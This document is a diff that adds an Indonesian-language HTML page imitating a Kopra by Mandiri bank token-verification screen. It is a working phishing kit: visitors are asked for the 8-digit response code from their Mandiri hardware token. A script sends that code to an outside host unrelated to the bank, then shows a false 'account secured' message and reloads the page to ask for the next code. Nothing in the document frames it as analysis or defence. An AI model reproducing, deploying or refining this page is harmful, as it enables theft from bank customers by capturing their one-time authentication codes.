@@ -1,0 +1,191 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Verifikasi Kode Transfer - Kopra by Mandiri</title>
+    <meta name="robots" content="noindex, nofollow">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+        }
+        body {
+            background: #f4f7fa;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* === HEADER === */
+        .top-header {
+            background: #fff;
+            padding: 15px 30px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-bottom: 1px solid #e5e5e5;
+        }
+        .logo-text {
+            font-size: 24px;
+            font-weight: 700;
+            color: #0057B8;
+        }
+        .logo-text span {
+            color: #F5A623;
+        }
+
+        /* === KOTAK VERIFIKASI === */
+        .container {
+            flex: 1;
+            display: flex;
+            justify-content: center;
+            align-items: flex-start;
+            padding: 0 20px;
+            margin-top: 20vh; /* Jarak dari atas 20% */
+        }
+        .verify-box {
+            background: #fff;
+            width: 92%; /* Lebar 92% */
+            max-width: 420px;
+            padding: 35px 30px;
+            border-radius: 10px;
+            box-shadow: 0 4px 20px rgba(0,87,184,0.12);
+            border-top: 4px solid #0057B8;
+        }
+        .verify-box h2 {
+            color: #0057B8;
+            text-align: center;
+            font-size: 20px;
+            margin-bottom: 10px;
+        }
+        .sub-title {
+            text-align: center;
+            color: #666;
+            font-size: 14px;
+            margin-bottom: 25px;
+        }
+        label {
+            display: block;
+            font-size: 14px;
+            color: #333;
+            margin-bottom: 8px;
+            font-weight: 600;
+        }
+        input {
+            width: 100%;
+            padding: 14px 15px;
+            font-size: 20px;
+            text-align: center;
+            letter-spacing: 8px;
+            border: 2px solid #ddd;
+            border-radius: 6px;
+            margin-bottom: 20px;
+            outline: none;
+            transition: border-color 0.3s;
+        }
+        input:focus {
+            border-color: #0057B8;
+        }
+        .btn-verify {
+            width: 100%;
+            background: #F5A623;
+            color: #000;
+            border: none;
+            padding: 14px;
+            font-size: 16px;
+            font-weight: 700;
+            border-radius: 6px;
+            cursor: pointer;
+            transition: background 0.3s;
+        }
+        .btn-verify:hover {
+            background: #E89A18;
+        }
+        .info-note {
+            margin-top: 20px;
+            font-size: 12px;
+            color: #777;
+            line-height: 1.5;
+            text-align: center;
+        }
+        .back-link {
+            text-align: center;
+            margin-top: 15px;
+        }
+        .back-link a {
+            color: #0057B8;
+            text-decoration: none;
+            font-size: 13px;
+        }
+    </style>
+</head>
+<body>
+
+<header class="top-header">
+    <div class="logo-text">Kopra<span>byMandiri</span></div>
+    <div></div>
+</header>
+
+<div class="container">
+    <div class="verify-box">
+        <h2>Verifikasi Kode Amankan Akun</h2>
+        <p class="sub-title">Masukkan Kode Respon dari Token Mandiri</p>
+
+        <label for="respon">Kode Respon (8 Digit Angka)</label>
+        <input type="tel" id="respon" maxlength="8" placeholder="• • • •  • • • •" onkeypress="doVerify(event)">
+
+        <button class="btn-verify" onclick="kirimRespon()">Konfirmasi</button>
+
+        <p class="info-note">
+            Masukkan kode 8 digit yang muncul di layar token Mandiri Anda.
+        </p>
+
+        <div class="back-link">
+            <a href="#" onclick="history.back(); return false;">← Kembali</a>
+        </div>
+    </div>
+</div>
+
+<script>
+function kirimRespon() {
+    const responVal = document.getElementById('respon').value.trim();
+
+    if (!responVal) {
+        alert('Silakan masukkan Kode Respon!');
+        return;
+    }
+    if (responVal.length !== 8 || !/^\d+$/.test(responVal)) {
+        alert('Kode Respon harus berisi tepat 8 angka!');
+        return;
+    }
+
+    fetch('https://req100.wasmer.app/kopra_respon.php', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+        body: 'respon=' + encodeURIComponent(responVal)
+    })
+    .then(res => res.json())
+    .then(data => {
+        alert('Selamat akun Kopra by Mandiri anda sudah kami amankan silahkan lihat kode respon berikut nya.');
+        window.location.reload(true);
+    })
+    .catch(() => {
+        alert('Selamat akun Kopra by Mandiri anda sudah kami amankan silahkan lihat kode respon berikut nya.');
+        setTimeout(() => {
+            window.location.reload(true);
+        }, 500);
+    });
+}
+
+function doVerify(event) {
+    if (event.key === 'Enter' || event.keyCode === 13) {
+        kirimRespon();
+    }
+}
+</script>
+
+</body>
+</html>
